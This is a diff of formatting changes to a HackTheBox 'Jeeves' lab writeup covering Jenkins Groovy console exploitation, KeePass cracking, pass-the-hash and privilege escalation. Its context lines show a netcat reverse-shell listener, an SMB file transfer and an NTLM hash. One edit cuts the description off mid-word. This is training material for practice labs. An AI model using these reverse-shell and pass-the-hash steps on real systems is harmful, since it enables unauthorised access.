@@ -1,6 +1,8 @@
 ---
 description: >-
-  Jeeves HackTheBox Medium Windows machine writeup covering Jenkins exploitation (Groovy Script Console), Breaking KeePass, PassTheHash (Psexec), and RottenPotato (SeImpersonatePrivilege), with practical commands, foothold analysis, and privilege escalation notes.
+  Jeeves HackTheBox Medium Windows machine writeup covering Jenkins exploitation
+  (Groovy Script Console), Breaking KeePass, PassTheHash (Psexec), and
+  RottenPotato (SeImpersonatePrivilege), with practica
 icon: windows
 layout:
   width: default
@@ -21,7 +23,9 @@ layout:
   actions:
     visible: true
 ---
+
 # Jeeves HackTheBox Writeup
+
 {% embed url="https://app.hackthebox.com/machines/114" %}
 
 {% hint style="warning" %}
@@ -155,13 +159,13 @@ println "ipconfig".execute().text
 
 To obtain remote access, we proceed as follows:
 
-1. ** Listen to our machine on port 443**:
+1. \*\* Listen to our machine on port 443\*\*:
 
 ```bash
 rlwrap nc -nvlp 443
 ```
 
-2. ** Run the following script in the Groovy** console to establish a shell reverse:
+2. \*\* Run the following script in the Groovy\*\* console to establish a shell reverse:
 
 {% code overflow="wrap" %}
 ```groovy
@@ -186,7 +190,7 @@ In the **Documents** directory of the user **Kosure**, we find a file with the *
 
 <figure><img src="../../../.gitbook/assets/{B4F89894-B8DC-43D7-8F49-C5C0AD0387CD}.png" alt=""><figcaption></figcaption></figure>
 
-** Transfer from Keepass file to our host machine**\
+\*\* Transfer from Keepass file to our host machine\*\*\
 We create an SMB server from our Linux machine to transfer the file. For this we use `smbserver.py`:
 
 ```bash
@@ -240,7 +244,7 @@ After entering the **moonshine1** password, we access several passwords, includi
 aad3b435b51404eeaad3b435b51404ee:e0fb1fb85756c24235ff238cbe81fe00
 ```
 
-#### ** Audit of NTLM v2 hash with CrackMapExec**
+#### \*\* Audit of NTLM v2 hash with CrackMapExec\*\*
 
 We check if the hash corresponds to an account **Administrator** with **CrackMapExec**:
 
